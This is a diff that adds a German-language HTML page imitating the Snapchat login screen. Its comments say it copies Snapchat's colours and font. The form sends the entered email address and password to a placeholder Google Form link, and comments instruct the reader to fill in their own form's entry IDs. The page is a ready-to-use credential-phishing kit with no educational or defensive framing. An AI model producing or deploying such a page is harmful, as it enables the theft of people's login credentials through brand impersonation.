@@ -1,0 +1,106 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Snapchat - Anmelden</title>
+    <!-- Snapchat Farben und Schriftart imitieren -->
+    <style>
+        body {
+            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            background-color: #f9f9f9;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+        .login-box {
+            background-color: white;
+            padding: 40px;
+            border-radius: 12px;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.1);
+            text-align: center;
+            width: 350px;
+        }
+        .snapchat-logo {
+            color: #FFFC00; /* Snapchat Gelb */
+            font-size: 70px;
+            margin-bottom: 20px;
+        }
+        h1 {
+            color: #333;
+            font-size: 24px;
+            margin-bottom: 30px;
+        }
+        .input-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+        .input-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 14px;
+            color: #666;
+        }
+        .input-group input[type="text"],
+        .input-group input[type="password"] {
+            width: calc(100% - 20px);
+            padding: 12px;
+            border: 2px solid #ddd;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: border-color 0.3s;
+        }
+        .input-group input:focus {
+            border-color: #FFFC00;
+            outline: none;
+        }
+        /* Der gelbe Anmelde-Button */
+        .login-button {
+            background-color: #FFFC00;
+            color: #000000;
+            border: none;
+            padding: 14px 30px;
+            border-radius: 30px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.2s, transform 0.1s;
+            width: 100%;
+        }
+        .login-button:hover {
+            background-color: #e6ee00;
+            transform: translateY(-1px);
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-box">
+    <div class="snapchat-logo">👻</div> 
+    <h1>Melde dich bei Snapchat an</h1>
+    
+    <!-- Das Formular ist hier! -->
+    <form action="<YOUR_GOOGLE_FORM_LINK>" method="POST">
+        
+        <!-- E-Mail-Feld -->
+        <div class="input-group">
+            <label for="email">E-Mail-Adresse</label>
+            <input type="text" id="email" name="entry.XXXXXX" required>
+            <!-- HINWEIS: Ersetze 'XXXXXX' durch die tatsächliche ID deines Google Formulars! -->
+        </div>
+
+        <!-- Passwort-Feld -->
+        <div class="input-group">
+            <label for="password">Passwort</label>
+            <input type="password" id="password" name="entry.YYYYYY" required>
+            <!-- HINWEIS: Ersetze 'YYYYYY' durch die tatsächliche ID deines Google Formulars! -->
+        </div>
+
+        <button type="submit" class="login-button">Anmelden</button>
+    </form>
+</div>
+
+</body>
+</html>
